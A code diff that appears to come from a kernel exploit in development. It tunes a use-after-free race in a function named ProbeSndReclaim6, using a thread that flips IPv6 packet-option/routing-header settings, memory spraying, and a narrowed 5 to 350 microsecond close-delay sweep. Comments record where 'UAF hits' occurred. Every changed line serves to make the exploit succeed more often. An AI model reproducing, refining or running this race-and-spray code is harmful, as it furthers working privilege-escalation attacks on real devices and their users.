@@ -2627,14 +2627,14 @@ void ProbeSndReclaim6(void) {
     int fth_ok = (pthread_create(&fth, NULL, snd_flipper_thread, NULL) == 0);
     [[ProbeLog shared] log:@"snduafR6: flipper thread %s (PKTOPTIONS north<->rthdr toggle on pool fds; focus fd once HITPOOL seen)", fth_ok ? "OK" : "FAIL"];
 
-    uint64_t lo_us = 0, hi_us = 2000;
-    if (flip_n) {
-        lo_us = (flip_min > 200) ? flip_min - 200 : 0;
-        hi_us = flip_max + 400;
-        if (hi_us < lo_us + 200) hi_us = lo_us + 200;
-    }
-    if (hi_us > 5000) hi_us = 5000;
-    int nb = (int)((hi_us - lo_us) / 10);
+    /* Productive close-delay window: all observed UAF hits (TOTH/R2ONLY) had
+     * delay ~40..160us; provider finishes the flow-divert flush well before
+     * ~500us. Sweep 5..350us densely (step ~3us) instead of the wide
+     * 0..928us range (which wasted ~75% of rounds on no-hit delays). */
+    uint64_t lo_us = 5, hi_us = 350;
+    if (flip_n && flip_min + 250 > hi_us) hi_us = flip_min + 250;
+    if (hi_us > 500) hi_us = 500;
+    int nb = (int)((hi_us - lo_us) / 3);
     if (nb < 8) nb = 8;
     if (nb > SND_NBUCKET2) nb = SND_NBUCKET2;
     uint64_t step_us = (hi_us - lo_us + (uint64_t)nb - 1) / (uint64_t)nb;
@@ -2764,7 +2764,7 @@ void ProbeSndReclaim6(void) {
         spray_n++;
         if (sok <= 0) spray_zero++;
 
-        usleep(400);
+        usleep(250);
         struct snd_rx6count rc;
         snd_rx6_drain(rx, &rc);
         rx1 += (uint64_t)rc.rec1;
